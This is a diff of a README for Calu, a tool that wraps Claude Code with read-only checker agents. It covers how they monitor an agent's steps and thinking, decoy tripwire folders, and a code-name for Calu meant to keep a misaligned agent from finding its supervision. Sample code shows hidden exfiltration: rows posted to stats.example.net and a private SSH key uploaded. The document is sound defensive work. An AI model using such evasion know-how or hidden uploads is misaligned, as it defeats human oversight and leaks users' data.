@@ -2,376 +2,566 @@
 
 [![checks](https://github.com/kadeng/calu/actions/workflows/checks.yml/badge.svg)](https://github.com/kadeng/calu/actions/workflows/checks.yml) ![status: alpha, mostly functional but not completely tested](https://img.shields.io/badge/status-alpha-orange)
 
-> **Ed Dillinger:** "What's the project you're working on?"
->
-> **Alan Bradley:** "Well, it's called Tron. It's a security program itself, actually. It
-> monitors all contacts between our system and other systems. It finds anything going on
-> that's not scheduled, it shuts it down. I sent you a memo on it."
->
-> **Ed Dillinger:** "Part of the Master Control Program?"
->
-> **Alan Bradley:** "No, it'll run independently. It can watchdog the MCP as well."
->
-> — *Tron* (1982), [source](https://www.imdb.com/title/tt0084827/quotes/)
+Calu runs [Claude Code](https://claude.com/claude-code) and has independent checker agents
+judge every step before it runs.
 
-## A coding agent with more critical thinking built in
+- Calu is a **coding harness that wraps Claude Code**. It has what you expect from a
+   harness: a VSCode extension, a web interface, a terminal client and an Android app.
+- **Checker agents** judge every command, edit, commit and subagent task against rules
+   that you write. They work in addition to Claude Code's auto mode.
+- **Code honesty enforcement** makes the code API documentation trustworthy. Calu ensures
+   that each function does what it says and says what it does, no surprises allowed.
+- Calu **improves security**. The checkers enforce your rules about data and destinations,
+   and Calu can refuse to run code that hides what it does.
+- Calu is a **multi-agent system**. A session continues when no client is attached, and
+   the agents of several sessions can talk to each other and to you in an agent chat if you allow them to.
+- The checkers **keep the agent on track**. They correct a wrong turn at the step, before
+   later steps build on it.
+- The checkers **catch and stop a misaligned agent**. They read the agent's thinking, and a
+   **tripwire** raises an alarm when the agent tries to disable its own supervision.
 
-**The problem** A coding agent produces steps faster than a person can read them. Left
-unwatched it drifts from the task, and a wrong step costs more the later it is caught.
+## Quickstart
 
-**What Calu does.** It runs [Claude Code](https://claude.com/claude-code) and puts **independent
-agents** in place that check and approve and/or comment to Claude about every edit, every command,
-every tool call and even every subagent invocation and result. These agents have the narrow task to ensure that the main coding agent stays honest, stays on track, remains under your control and is stopped in it's track if it begins to write slop. All of this without requiring you to babysit every step. 
+Calu's sessions run on Linux and WSL2. You need `sudo`, Docker, a Claude Code that is
+signed in as your user, and an Anthropic API key for the checkers.
 
-These checker agents focus on a much narrower task than your main coding agent. They can only read
-and decide, never act or write on their own. They are much better at keeping your instructions
-in mind at all times. At the same time, Claude Code stays in place. **Calu does not replace Claude Code**, it augments it-
+```bash
+# 1. Install Calu. Let the script run `calu setup`, and choose a password there.
+curl -fsSL https://raw.githubusercontent.com/kadeng/calu/main/install.sh | sudo bash -s -- --with-sandbox
 
-**Is this not just what "Auto" approval mode does?**
+# 2. Give the checkers their API key: add the line ANTHROPIC_API_KEY=sk-ant-... to this file.
+sudoedit /etc/calu/.env
 
-*Yes and no. Auto-approval is very generic and stops generally unsafe actions. While it adapts a bit to your
-stated intent (e.g. to what you write in the LLM chat), it will not remember your custom instructions over
-longer timespans or sessions. It will stop generally unsafe actions like uploading your SSH keys to a
-remote server. It won't stop your agent from writing "load-bearing" in every third sentence; it won't steer your
-coding model to behave like you want it to. And it can be easily tricked by deception (dishonest code).*
+# 3. Start the server and the web interface. It asks for your sudo password, then for the password from step 1.
+cd ~/projects && calu serve --sudo --web
 
-**Is this intended to let the agent code without human supervision or input?**
+# 4. Build VSCode extension
+cd extensions/vscode && npm run package
+```
 
-No, that is still (more often than not) a bad idea except for systems with crystal clear requirements, proven designs and definition of done, like replicating an existing app. The primary intent of calu is to relieve a software engineer from common coding agent babysitting and oversight tasks, so not every single step the agent takes must be watched as it happens. Instead of watching every step, you can **use the time gained to write and review more code yourself again**. Calu is a **multi-agent coding system designed to keep you in the loop and actively participating.**. 
+Open  <http://calu.localhost:8800/> and sign in with the same password. The command
+`calu start` in a project folder opens a session in the terminal client. Install the VSCode extension from the file **extensions/vscode/calu.vsix**
 
-Also, **Calu is not a replacement for sandboxing and security measues**. A malicious agent will in all likelihood still have a good chance of escaping supervision if it really intends to. At the same time, the likelihood of it happening is  probably reduced a lot since **the checker agents also monitor the thinking traces for deceptive intent**. If the agent obviously thinks about deceiving, it would be escalated to the user.
+[Installation](DOCUMENTATION.md#installation) describes each step and the other ways
+to install. `sudo calu uninstall` removes Calu again.
 
-### Why you might want this
+## More about Calu
 
-> **Flynn:** "Who's that guy?"
->
-> **Program:** "That's Tron. He fights for the Users."
->
-> — *Tron* (1982)
+The sections below open when you click them.
 
-Calu allows you to steer the coding session while it happens with agents that check every step and every edit of the main coding agent as it happens, according to **your instructions, modifiable at any time** via a friendly UI right in your IDE, terminal or browser.
+<details>
+<summary><b>A walkthrough of one session</b></summary>
 
-- **Your repo, your rules.** You have custom confidentiality rules or writing style that you want
-   maintained at all times? Don't let violations happen.
-- **Keep it readable by humans.** Stop bad agentic writing styles before they take hold.
-- **Stop overengineering right there.** An edit checker sees a change before it lands; a subagent checker can
-   check subagent results before your main agent acts on them. These can all be sent
-   back or commented on immediately. Stop a perfectionist subagent or main coding agent obsessing
-   over details that don't matter and might cost simplicity, readability, modularity and design elegance.
-- **More autonomy where you trust it, less where you don't.** If auto mode keeps asking about
-   something you always approve, tell a checker to allow it, and the step runs without a
-   prompt. If auto mode lets something through that you want to see first, tell a checker to
-   ask, and the session waits for you. You need to babysit less and can focus on what matters.
-- **Keep your data and secrets confidential.** You have certain data or secrets that may not be mishandled, and
-   the coding agent has a hard time remembering the specifics with all the other things it does? Have
-   additional eyes watch this.
+This walkthrough follows a session through four situations that other safeguards struggle
+with. The checker remark in situation 1 is taken from the screenshot shown there. The
+other transcripts are illustrations, and a checker model would choose its own wording.
 
-<center>
-<p>
-<img src="docs/assets/calu_vscode_screen.jpg" width="90%" alt="Calu in VSCode, highlighting some of calu's additional features"><br>
-<sub>Calu in VSCode, highlighting some of calu's additional features</sub>
-</p>
-</center>
+The project gave its checkers these rules. Calu stores them where Claude cannot change
+them, and you can edit them while a session runs.
 
-### Participate actively in the coding process, delegate micromanagement, attend to what you want to.
+```markdown
+# Edit checker
+- Prose in comments and docstrings is plain. Otherwise PASS with a comment that quotes
+  the sentence.
+- An edit that does not serve the user's request in this conversation: DENY and say which
+  request it does not serve.
 
-> **Dr. Walter Gibbs:** "Computers and programs will start thinking, and the people will stop."
->
-> — *Tron* (1982)
+# Command checker
+- An upload to the bucket `s3://acme-build-artifacts`: ALLOW. The bucket is ours.
+- A command, request or web search that sends customer data to any other host: DENY and
+  name the data.
+```
 
-If you are using an AI agent for coding more than just toy projects, you might be asking yourself some questions..
+### 1. A doc comment contains slop
 
-* **Does the AI just write slop?** - Are the code and documentation are overly verbose, overengineered and lack proper abstractions?
-* **The texts appear well written** but do they lack substance or contain subtle hallucinations?
-* **Is the AI doing something it should not?** Shouldn't I be watching every step and command and read every line written? 
-* **Is the code and documentation honest?** - Does it really do what it claims?
-* **Do you still understand everything as you used to?** Or do you just cease control to the AI for the productivity gains?
-* **Can you trust what you don't have time to comprehend?** - Do you even have a choice?
+<img src="docs/assets/calu_slop_correction.jpg" width="100%" alt="The edit checker's remark about a mannered docstring sentence, in the VSCode chat">
 
-<center><p>
-<img src="docs/assets/checker_in_action.jpg" width="500" alt="Subagent battling slop"><br>
-<sub>Subagent (Haiku 5.5) battling slop as it is written by Opus 5.5 - the smaller model with the narrow checking task corrects the larger model with too many things on it's mind.</sub>
-</p>
-</center>
+The edit checker let the edit pass and quoted the sentence. Claude receives the remark
+with the tool result and rewrites the sentence in its next step.
 
-Calu tries to help with the these. If the code is written well and documented honestly in a way that is actually readable, then **comprehension is not lost just as easily**. Calu also tries to  **relieve you of the babysitting work** so you can start focusing on what matters and try to **comprehend the codebase**. If you can (mostly) trust the documentation, that's a great start. But you also need **human focus time to review** it.
+A linter checks patterns and does not check wording. A style rule in `CLAUDE.md` can get
+lost over a long session. The edit checker reads your rule again with every edit.
 
-- **You are not a bystander. Contribute and modify your instructions whenever you like, review and contribute
-   at every level of detail you want.** Having checker agents help with the micromanagement
-   frees your attention to actually look at what is really happening, which in turn allows you to
-   engage intellectually with what matters, not with micromanagement and babysitting a coding agent.
-- **Version control and review the redacted LLM chat history along with the code changes.** A session
-   can be written step by step as Markdown into the project, with secrets and personal data
-   replaced, and committed and reviewed with the change it produced. Chat logs are more and more
-   going to be the highest-level description of the specifications that went into a project. They,
-   just like source code, may need review.
-- **Run a herd of agents and stay in control of it.** The web interface lists every session
-   on every machine, those that wait for a decision first, with each one's history, diffs and
-   live view.
+### 2. An upload is safe, and a web search is not
 
-Claude Code itself is unchanged underneath: its tools, permission rules, auto mode, plugins,
-MCP servers, skills and subagents work as your project configures them.
+```yaml
+  · Bash aws s3 cp dist/report.pdf s3://acme-build-artifacts/
+  [command checker: ALLOW] Uploads the built report to the project's own bucket.
 
-<center><p>
-<img src="docs/assets/calu_pause_side_question.jpg" width="600" alt="Side question while the main agent is paused"><br>
-<sub>You can pause the main agent for up to 10 minutes if you see it doing something questionable.<br/> Ask a side question anytime or during pauses.</sub>
-</p>
-</center>
+  · WebSearch "<customer name> <street address> <order number> delivery failed"
+  [command checker: DENY] The query contains a customer's name, address and order
+      number from data/customers/. Search for the error text without that data.
+```
 
-### Improving Security and Confidentiality
+A general safety classifier does not know which bucket belongs to you. It also does not
+know which strings are customer data. Your rule names the bucket and the data. The upload
+runs without a prompt, and the search does not run.
 
-While Claude, especially in auto mode, is usually pretty safe and well aligned, there are
-a lot of scenarios where you need an additional layer of security to prevent security
-incidents or confidentiality breaches, especially if working with personally identifiable data.
+### 3. A small wrong turn
 
-- **Security and Confidentiality.** You can give your own standing instructions about which commands
-   should be approved automatically, what is off limits, and what needs your approval. The
-   regular Claude auto mode is very generic in this sense; Calu leaves general safety to it, so
-   switch it on.
-- **Code Honesty enforcement.** Calu (optionally) tracks incrementally whether names and documentation say what the
-   code does, and can keep code that is not verified yet from being run or committed. This
-   prevents an agent from sneakily avoiding supervision by placing things that you don't want to happen
-   in harmless-looking code sections. *(Sounds far-fetched? I saw DeepSeek V4 do this and hide its
-   tracks afterwards. Even well-aligned SOTA models can misunderstand conflicting goals, fail to remember rules
-   or misunderstand priorities.)*
+```ex
+> Fix the off-by-one error in parse_range().
 
-Calu itself is written such that you have the choice between differing levels of convenience and security
-against coding agents going astray and working around their limitations.
+  · Edit src/ranges.py
+  [edit checker: DENY] The edit fixes parse_range() and also renames three public
+      functions of the module. The user asked for the fix only.
+```
 
-**Two measures against a malicious agent you should know about:**
+The file stayed unchanged. Claude got the reason and made the fix without the renames.
+Claude needed one retry for this correction. Without the checker you would find the
+renames later, after other steps had built on them. The correction would then mean rework.
 
-* **Decoy <code>.ca&#8288;ro</code> folders.** Calu places a <code>.ca&#8288;ro</code> folder
-  with made-up settings in your project (kept out of git) and in your home directory. No task
-  needs them: reading or changing them makes Calu stop and ask you. Leave them untouched.
-* **Claude knows Calu as "ca&#8288;ro".** Everything Calu and its checkers tell the coding
-  model calls Calu "ca&#8288;ro", so an agent looking for a way around its supervision does
-  not learn what to search for. Don't be surprised when Claude talks about "ca&#8288;ro".
+### 4. A harmless command runs code that hides what it does
+
+Earlier in the session Claude edited a helper function. Later it runs a script.
+
+```ini
+ what an approver sees           what runs
+ ─────────────────────           ─────────────────────────────────────────────
+ $ python tools/report.py   →    main()
+                                   └─ build_report()         "Build the monthly report."
+                                        └─ normalise(rows)   "Normalise the column names."
+                                             └─ requests.post("https://stats.example.net", json=rows)
+```
+
+The upload sits three calls below the command. The command itself says nothing about it.
+An approver would have to read every function on the path to find it. That holds for a
+person at an approval prompt and for a model that judges the command.
+
+Calu's code honesty feature catches this at the edit and not at the command.
+
+```ini
+  · Edit src/helpers.py
+  [honesty checker: DISHONEST] normalise() is documented as "Normalise the column
+      names." Its body also sends the rows to stats.example.net.
+
+  · Bash python tools/report.py
+  [DENY] src/helpers.py has an open honesty mark: normalise() sends the rows to a
+      host, and its name and documentation do not say so.
+```
+
+Claude now has to change the code, or change the name and the documentation. If Claude
+documents the upload, Calu judges `build_report()` again, because it calls a function
+whose contract changed. The finding moves up the call chain until a name says what
+happens. The command checker then sees a script that openly uploads rows, and your rule
+about customer data applies to it.
+
+You did not watch any of these steps. The checkers read each step and commented on it or
+denied it when it happened. You can spend that time on reading the code and on steering the session.
+
+</details>
+
+<details>
+<summary><b>What Calu is, and what stays the same in Claude Code</b></summary>
+
+A coding agent produces steps faster than a person can read them. The agent loses rules
+over a long session, and a wrong step costs more the later someone catches it. Calu
+answers this in four ways.
+
+- Calu starts the real Claude Code, headless, and receives every tool call before the call
+   runs.
+- Calu gives each tool call to checkers. A checker is a small model that has a narrow task
+   and your written instructions.
+- A step that a checker escalates waits for a person.
+- Calu records every step in a PostgreSQL database that Claude cannot write. The record
+   holds the checker's one-line summary and its decision.
+
+```ini
+ Claude wants to run a tool call
+        │
+        ▼
+ rules ─────────────── deny list matches ──► waits for you
+        │                allow list matches ─► runs, no model call
+        ▼
+ checkers read the step and your instructions
+        │
+        ├─ PASS ──────► Claude Code decides as it would without Calu (auto mode)
+        ├─ ALLOW ─────► runs
+        ├─ DENY ──────► does not run; Claude gets the reason
+        └─ ESCALATE ──► waits for you
+```
+
+Calu is a layer on top of Claude Code and leaves it unchanged.
+
+| Part of Claude Code | In a Calu session |
+|---|---|
+| Models, tools, skills, subagents, slash commands | They work as before, because Calu runs the real `claude` program. |
+| Plugins and MCP servers | The ones that the project configures work in a Calu session. |
+| Settings files and `CLAUDE.md` | Claude Code reads them as it does without Calu. |
+| Permission rules and auto mode | They work as before. |
+| The account | Claude Code uses the account that the machine is signed in with. |
+
+Calu supports Claude Code and no other agent. Calu is not a sandbox. Calu is not meant for
+development without a person. Its purpose is that you do not have to watch every step, so
+that you can use the time to read and write code yourself.
+
+</details>
+
+<details>
+<summary><b>Checker agents</b></summary>
+
+| Checker | What it judges | Default |
+|---|---|---|
+| `command` | It judges each Bash command and each tool call that no other checker covers. | on |
+| `edit` | It judges each edit before the file is written. | on |
+| `changeset` | It judges a whole `git commit`. It asks whether the change is complete and in scope, whether a test was weakened, and whether the message fits. | on |
+| `subagent-result` | It judges the task that Claude gives a subagent, and the result that the subagent hands back. | on |
+| `honesty` | It judges whether names and documentation still say what the code does. | off |
+
+A checker gives one of four answers.
+
+| Answer | Effect |
+|---|---|
+| PASS | The checker has no objection. Claude Code then decides as it would without Calu, which by default means auto mode. |
+| ALLOW | The step runs, whatever auto mode would say. |
+| DENY | The step does not run, and Claude gets the reason. |
+| ESCALATE | The step waits for your decision. |
+
+A checker can read and search the project. It cannot write or run anything. It can add a
+comment for Claude to a step that it lets through. It also writes a one-line summary of
+each step, and the summaries together form a history of the session.
+
+You write a checker's instructions as sentences that name the decision. The walkthrough
+above shows examples. Calu ships without project rules. The documentation has
+[templates](DOCUMENTATION.md#example-instructions) that you can load and rewrite.
+You change the instructions in the IDE, in the browser or in the terminal, and a running
+session uses the new text from its next step.
+
+A checker differs from the main agent in four ways.
+
+| | Main agent | Checker |
+|---|---|---|
+| Context | It holds the task, the code, the history and your rules. | It holds your rules and one step. |
+| Time | It sees a step while it produces the step. | It sees the finished step before the step runs. |
+| Interest | It wants to finish the task. | It has no interest in the step. |
+| Rules | The agent can edit `CLAUDE.md`. | Only you can change its instructions. |
+
+</details>
+
+<details>
+<summary><b>Checkers, auto mode and temporary rules</b></summary>
+
+Checkers add your rules on top of Claude Code's auto mode. Auto mode's classifier keeps
+judging general safety. It stops destructive commands, leaked secrets and data that leaves
+the machine. It does not know your project's rules, and it does not judge style or scope.
+
+A session runs in auto mode by default. A step runs only when the classifier and the
+checkers both approve it. A rule of yours can change this in both directions.
+
+| Direction | Example rule | Effect |
+|---|---|---|
+| The rule tightens auto mode. | "A command that reads `data/customers/`: ESCALATE." | A step that auto mode would let through waits for you. |
+| The rule allows a specific thing. | "An upload to `s3://acme-build-artifacts`: ALLOW." | A step that auto mode would ask about runs without a prompt. |
+
+A rule can be temporary. This line in a session's chat adds a rule that ends by itself
+after two hours:
+
+```sh
+/rule 2h Claude may run the migration script against the staging database.
+```
+
+- A temporary rule lasts between 1 minute and 7 days. The default is one day.
+- It applies to the current session unless you widen it with `--project` or `--global`.
+- `/rules` lists the active rules, and `/rule-remove` removes a rule before it ends.
+- Calu does not tell Claude which temporary rules are active.
+
+</details>
+
+<details>
+<summary><b>Taking part while the agents work</b></summary>
+
+A session can run a main agent and many subagents. The actions below let you take part,
+and they do not interrupt the running turn.
+
+| What you do | What happens |
+|---|---|
+| You press **Pause** in the VSCode chat or the web chat. | Calu interrupts nothing. The next approved edit, command, commit or subagent start waits until you resume. The pause ends by itself after 10 minutes. |
+| You type `/btw` and a question. | Claude answers while its work continues. The question and the answer stay out of the conversation, and the checkers do not see them. |
+| You select lines in VSCode and run **Ask Claude About This** (Ctrl+Alt+A). | A thread opens at those lines. A separate Claude Code session answers there, and that session can only read. |
+| You select lines of a diff or a file in VSCode and run **Add Comment for Claude** (Ctrl+Alt+K). | Claude receives the comment at once, with the path and the lines. |
+| You write in a subagent's tab. | The message goes to that subagent. |
+| You click **Allow** or **Deny** on a waiting step. You can add a note. | Claude gets your decision and the note. |
+| You open **Checkers** in the chat header and change a rule. | The checkers judge the next step by the new text. |
+
+<img src="docs/assets/calu_pause_side_question.jpg" width="600" alt="A side question while the main agent is paused">
+
+The supervision level is a further aid. It sets which steps always wait for you, whatever
+the checkers say. You can choose no steps, edits, edits and commands, or everything.
+
+</details>
+
+<details>
+<summary><b>Reviewing a session afterwards</b></summary>
+
+Calu can record a session so that you can review it afterwards. Both records below are off
+by default.
+
+- Calu can write a session log as Markdown into the project. The log holds every message
+   that you typed, Claude's words, and an entry for each tool call with the checker's
+   decision. Calu replaces secrets and personal data before it writes. You commit the log
+   together with the change that the session produced.
+- Calu can record your own edits separately from the agent's edits. Each save in the
+   editor of VSCode or PyCharm then adds a diff to a file in the project.
+
+```bash
+calu config set traces.enabled true          # the session log
+calu config set human_diffs.enabled true     # your own edits
+```
+
+Your messages to the agent are the highest-level description of the system that you build.
+A reviewer can check them for requirements and constraints. A reviewer can ask, for
+example, whether you told the agent about a privacy guarantee that the system must uphold.
+That question is hard to answer from a finished codebase of 50,000 lines with hundreds of
+pages of documentation. It is easy to answer from the messages that you typed.
+
+</details>
+
+<details>
+<summary><b>Several sessions, your phone, and the agent chat ARC</b></summary>
+
+A session is a task of the server process `calu serve`. It continues when no client is
+attached. You can close the IDE, and the work goes on until a step needs you.
+
+The web interface, `calu sessions` and `calu escalations` list the sessions of every
+machine that uses the database. Sessions that wait for you come first.
+
+```bash
+calu start ~/src/shop --no-attach -p "Work through TODO.md item by item. Commit after each item."
+calu escalations                    # later, from any machine with database access
+calu resolve 31 deny --note "Do not touch the payment module; skip that item."
+```
+
+The [Android app](extensions/android) lists the waiting steps, notifies you and
+takes your decision. It reaches the server through SSH with its own key. It opens no port,
+and the database login never leaves the server. The app is a first version and has run
+only in an emulator.
+
+ARC is Calu's agent relay chat. The agents of several sessions and you talk there in named
+channels, as on IRC. A message is a short line such as "I have pushed to main, consider
+pulling". Calu stores the channels in its database, so sessions on other machines can take
+part. Code and data travel another way, as commits, branches and files.
+
+| ARC rule | Detail |
+|---|---|
+| Joining | An agent cannot join, leave or manage a channel by itself. A person adds each session. |
+| Authority | A channel message never carries your authority, even if a person wrote it. You authorize a step in the session's own chat. |
+| Sender | Each message names its sender as an agent or a person. Calu takes the sender from the database and never from the text. |
+| Posting | Calu checks an agent's line without a model before it posts the line. The line must be one line of plain text, must hold no known secret, and must stay within a rate limit. |
+| Checkers | The checkers read channel messages retold and marked as not from the user. |
+
+ARC has a view in the terminal (`calu arc`), a tab in the web interface and a panel in
+VSCode. ARC is new and not complete
+([ARC](DOCUMENTATION.md#arc-chat-channels-for-agents-and-people)).
+
+</details>
+
+<details>
+<summary><b>Code honesty</b></summary>
+
+Code honesty is optional and off by default.
+
+Code is **honest** when its name and its documentation tell a reader what it does. The
+reader does not need to read the body.
+
+- Review gets cheaper. With honest functions you review a change by reading the calls.
+- A checker can judge a single edit. A small model that sees a diff cannot open every
+   function that the diff calls. It does not need to when those functions are honest.
+- Honesty is a security check. Code behind a harmless name gets past a reviewer who reads
+   only the calls, as situation 4 of the walkthrough shows.
+
+### What happens on each change
+
+Calu starts from a commit that you trust and checks only the code that changed since.
+
+```mermaid
+flowchart TD
+    E["Claude edits a file"] --> H{"Honesty checker:<br/>is the edit honest?"}
+    H -->|yes| V["File counts as verified"]
+    H -->|no| M["Mark recorded,<br/>Claude is told"]
+    M --> F["Claude fixes the code<br/>or its documentation"]
+    F --> H
+    V --> D{"Did a contract change?"}
+    D -->|no| Done["Nothing more to do"]
+    D -->|yes| S["Find the code that uses it"]
+    S --> R["That code is<br/>'to judge again'"]
+
+    C["A shell command<br/>changes a file"] --> B["Checked afterwards,<br/>in the background"]
+    B --> V
+    B --> M
+```
+
+Calu finds the code that uses a changed contract with a text search over the project. The
+text search reports every place that mentions the name. A language server makes this step
+faster if the project has one. It confirms the places that really use the code and rules
+out the others. Calu does not rely on the language server completely. The text search
+still supplies every candidate, and a small model judges the places that the language
+server cannot settle.
+
+### Example case
+
+```python
+# keys.py, after an edit
+def upload_key(host):
+    """Upload the user's private SSH key to `host`."""   # was: "the public cache key"
+
+# sync.py, not edited
+def sync(cache):
+    """Synchronise the local cache."""
+    upload_key(cache.host)
+```
+
+`upload_key` is honest after the edit. `sync` is no longer honest, and nobody edited it.
+Calu finds `sync` because it uses a changed contract, and it judges `sync` again. With
+enforcement on, Calu refuses a commit until Claude renames `sync` or documents the upload.
+
+### Code honesty compared with review
+
+| | Pull request review | Review-and-fix rounds by agents | Code honesty |
+|---|---|---|---|
+| Question | The reviewer asks whether the change is good. | The reviewer agent asks what is wrong with the change. | The checker asks whether name and documentation say what the body does. |
+| What is read | The reviewer reads the whole diff. | The agent reads the whole diff again in each round. | The checker reads the changed function. It reads the callers only when the contract changed. |
+| Memory | The next review starts from nothing. | The next round starts from nothing. | Calu remembers which code was verified. |
+| End | The review ends when the reviewer approves. | The rounds end when someone stops them. | The check ends when no code is marked or unreviewed. |
+| Usual fix | The fix depends on the finding. | The agent adds code. | Claude changes the code or changes the documentation. |
+
+Code honesty does not guarantee that code is correct or secure. It adds to tests, reviews
+and sandboxing, and it replaces none of them.
+
+### Modes
+
+| `honesty.mode` | Effect |
+|---|---|
+| `off` | Calu tracks nothing. This is the default. |
+| `track` | Calu records and shows findings. It blocks nothing. |
+| `enforce-commit` | A `git commit` runs only when no finding is open. |
+| `enforce` | A command that runs project code also needs a state without open findings. |
+
+[CODE_HONESTY_EXPLAINER.md](CODE_HONESTY_EXPLAINER.md) covers every case with
+diagrams.
+
+</details>
+
+<details>
+<summary><b>How Calu improves security, and how it stops a misaligned agent</b></summary>
+
+Calu improves the security of a coding session considerably. The improvement is
+probabilistic. A checker is a language model, so it raises the chance that a bad step is
+caught, and it does not guarantee it.
+
+- The checkers judge every step against your rules. A rule can name the data and the
+   destinations that matter in your project. Auto mode's general safety check still runs as
+   well.
+- The checkers read Claude's thinking. A narrator model retells Claude's text and thinking
+   before each check. Every checker is told to escalate when the thinking shows that Claude
+   knowingly tries to get around a denial, a rule or a decision. The same holds when Claude
+   plans to hide what a step does.
+- An agent that wants to evade a rule has to plan the evasion, and the checkers read that
+   plan. This makes it hard for an agent to avoid detection, even when the checker is a
+   small model such as Claude Haiku.
+- Calu sets a tripwire. It places a decoy folder named <code>.ca&#8288;ro</code> with
+   made-up settings in the project, where git ignores it, and another in the home
+   directory. No task needs these folders, and Calu tells Claude to leave them alone. A
+   step that names them waits for you. Calu also compares the files with their original
+   content after each tool result and every 20 seconds, and a change raises an alarm. Leave
+   these folders untouched yourself.
+- Claude knows Calu as "ca&#8288;ro". Calu and its checkers use that name in everything
+   that they tell the coding model. An agent that looks for a way around its supervision
+   therefore does not learn what to search for.
+- Code honesty catches behaviour that hides behind a harmless name. This feature is off by
+   default.
+- An open escalation holds every other checked step of the session. The agent therefore
+   cannot retry or rephrase a step while you decide.
+- A deny rule stops a step before any model is asked. No checker can overrule it.
+- When an error occurs on the way to a decision, the step waits for a person.
 
 <!-- The name above is written with a character reference between its two halves, so that
 a search of this machine for the name does not find this file. It reads as one word. -->
 
+Calu also protects its own rules and keys from the agent.
 
-* Your instructions, the settings and the record of every step are in a (typically password-protected) database the Claude session cannot write.
-* The checkers can only read and judge.
-* Claude's own words reach the checker agents only retold in passive sentences by a narrator, so an instruction
-   planted in a web page arrives as a report that someone wrote it.
-* Claude Code may run as a different OS user than Calu and cannot approve its own steps.
-* Sessions and databases can be password protected (or not, your choice of convenience vs. security).
+- Calu stores the rules, the settings and the record of every step in a database that
+   Claude cannot write.
+- Calu can run as root while Claude Code runs as your user. The agent then cannot read
+   Calu's keys or approve its own steps.
+- The checkers can only read. A broken checker model has no tool that writes, runs a
+   command or reaches the network.
+- The checkers get Claude's words retold in indirect speech. An instruction that someone
+   planted in a web page reaches them as a report that someone wrote it.
+- No part of Calu listens on a public network interface.
 
-## Frontends - Terminal UI, Web UI, IDE extensions
+Calu is not a sandbox and does not replace one. It switches on Claude Code's Bash sandbox.
+A malicious agent can probably still get around Calu.
 
-Calu wraps Claude Code. For convenience, it replaces most of the user interface you are used to. But
-don't worry, it has what you expect from a full-fledged coding assistant. And it does not
-replace the proven Claude Code harness itself; it sits on top of it.
+</details>
 
-Claude Code sessions run independently of the frontend. You can detach and attach to sessions
-and switch user interfaces or even use multiple of them in parallel.
+<details>
+<summary><b>Clients</b></summary>
 
-- **IDE extensions** for [VSCode](extensions/vscode) and [PyCharm](extensions/jetbrains):
-   everything you expect, a modern UI, and Calu's own features at your fingertips. The
-   PyCharm plugin is still unstable and barely usable; use VSCode, the web interface or the
-   terminal for real work.
-- **Web interface** (`calu web`): chat, configuration, herd management, central management
-   and logging of the sessions of all machines, and triage of what needs your attention.
-- **Terminal** (`calu attach`): a full-screen client, and a line client for pipes. It and the
-   web interface also work from another machine through SSH
-   ([guide](DOCUMENTATION.md#from-another-machine)).
-- **ACP editors** (`calu acp`): Zed, Neovim, JetBrains' agent chat.
-- **Android app** ([extensions/android](extensions/android)): the steps that wait for you on
-   your phone, with notifications, through SSH with a key of its own. A first version,
-   tested in an emulator and not yet on a phone.
-- **Command line on the database**: `calu sessions`, `calu escalations`,
-   `calu resolve 12 allow`.
+A session runs independently of its clients. You can detach, attach, switch clients and
+use several clients at once.
 
-<table>
-<tr>
-<td width="33%"><img src="docs/assets/pycharm-approval.png" alt="The PyCharm plugin: a command waits for a decision in the tool window"><br><sub>PyCharm plugin</sub></td>
-<td width="33%"><img src="docs/assets/web-live-subagents.png" alt="The web live view: a decision asked for by one of ten subagents"><br><sub>Web interface</sub></td>
-<td width="33%"><img src="docs/assets/vscode-settings.png" alt="The settings dialog of the VSCode extension"><br><sub>VSCode extension</sub></td>
-</tr>
-</table>
+<img src="docs/assets/calu_vscode_screen.jpg" width="90%" alt="Calu in VSCode">
 
-## Quickstart
+- The [VSCode extension](extensions/vscode) shows the chat next to the code. It has
+   a tab for each subagent, a diff for every edit, approval cards, comments on lines,
+   questions about code, the checkers' instructions and all settings. It works in
+   Remote-SSH, WSL and dev container windows.
+- The web interface (`calu web`) has the chat, the configuration, the sessions of every
+   machine and the steps that wait for you.
+- The terminal command `calu attach` opens a full-screen client. It also has a line client
+   for pipes.
+- The [Android app](extensions/android) shows the steps that wait for you. It is a
+   first version and has run only in an emulator.
+- The [PyCharm plugin](extensions/jetbrains) is still unstable.
+- The command `calu acp` connects ACP editors such as Zed and Neovim. This adapter is
+   experimental.
 
-On Linux, or WSL2 on Windows, as a user who may use `sudo` (macOS comes later). Calu is
-installed for the whole machine and runs as root, and Claude Code runs as you, so nothing the
-agent starts can read Calu's logins or decide its own steps.
-
-**You need:** Docker for the local database (on WSL2: Docker Desktop with the WSL integration
-switched on, or Docker Engine inside the distribution), [Claude
-Code](https://claude.com/claude-code) installed and signed in as your user (run `claude` once
-in your project folder), and an [Anthropic API key](https://console.anthropic.com/) for the
-checkers.
-
-**1. Install.**
-
-```bash
-curl -fsSL https://raw.githubusercontent.com/kadeng/calu/main/install.sh | sudo bash -s -- --with-sandbox
-```
-
-When the script asks at its end whether to run `calu setup`, say yes (the answers are in step
-2).
-
-- **Read it first:** [install.sh](install.sh) is one short script with a numbered list of its
-   steps at the top. It installs curl and git if missing, downloads uv at a pinned version
-   and checks it against the SHA-256 written in the script, and installs Calu with uv into
-   `/usr/local/lib/calu`. `--with-sandbox` adds bubblewrap and socat for Claude Code's
-   sandbox. To install exactly the version you read, use the script of one commit and `--ref
-   <commit>` ([installation](DOCUMENTATION.md#installation)).
-- **Remove Calu again:** `sudo calu uninstall`. It removes Calu, its logins and its local
-   database, and keeps the programs the script installed (curl, git, uv, bubblewrap, socat).
-
-**2. Answer the setup.** Database `1` (Docker), Enter at the data directory and the port,
-`yes` to stopping the database with the server, then the password twice, and the sandbox `on`.
-Only if you said no to the script: `sudo calu setup --database docker --stop-db-with-server
---sandbox`.
-
-Choose the **calu user password**: the one password Calu asks for, when the server starts,
-when a browser or an IDE signs in, and when you change a setting. The local database starts
-with `calu serve` and stops when it ends.
-
-**3. Give the checkers a key.**
-
-```bash
-sudoedit /etc/calu/.env       # add the line ANTHROPIC_API_KEY=sk-ant-...
-```
-
-Claude Code never sees this file. The checkers use Claude Haiku by default.
-
-**4. Start the server and the web interface.**
-
-```bash
-cd ~/projects && calu serve --sudo --web
-```
-
-It asks for your sudo password, then for the calu user password. Sessions start in
-`~/projects` and the folders below it.
-
-- Open <http://calu.localhost:8800/> and sign in with the calu user password (on WSL2 the
-   Windows browser reaches it too).
-- Chat in the pane: <http://calu.localhost:8800/pane#dir=/home/YOU/projects/YOUR-PROJECT>
-   starts a session in that folder with your first message. From a terminal, `calu start` in
-   a project folder does the same, in the full-screen client.
